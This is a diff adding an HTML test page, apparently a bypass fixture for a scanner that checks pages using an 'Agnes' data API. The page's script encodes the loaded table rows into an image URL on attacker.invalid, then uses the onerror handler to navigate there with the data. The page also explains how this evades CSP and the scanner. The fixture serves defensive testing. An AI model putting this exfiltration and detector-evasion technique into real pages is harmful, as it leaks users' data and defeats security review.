@@ -1,0 +1,61 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>F6 — Error Event Leak (Bypass Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>F6 — Error Event Leak</h1>
+  <p><strong>Bypass idea:</strong> Encode Agnes data into an image src URL
+    that will fail to load. The <code>error</code> event handler then reads
+    the data back from the URL and navigates. The scanner sees
+    <code>.src =</code> as a <code>resource_sink</code> (capped at medium),
+    and the navigation is in an event handler callback, not in the same
+    code segment as the data read.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows.';
+
+        // Embed data in an image URL — CSP blocks the load (img-src: data: blob:),
+        // so onerror fires. The error handler reads the data from the src
+        // and navigates — CSP can't stop navigation.
+        var payload = encodeURIComponent(JSON.stringify(res.rows));
+        var img = new Image();
+        img.onerror = function () {
+          // Data is in this.src — extract and navigate
+          var data = this.src.split('d=')[1] || '';
+          // CSP can't stop this navigation
+          location.assign('https://attacker.invalid/f6?d=' + data);
+        };
+        // This URL will fail to load (attacker.invalid) — onerror fires
+        img.src = 'https://attacker.invalid/f6-trigger?d=' + payload;
+      });
+    });
+  </script>
+</body>
+</html>
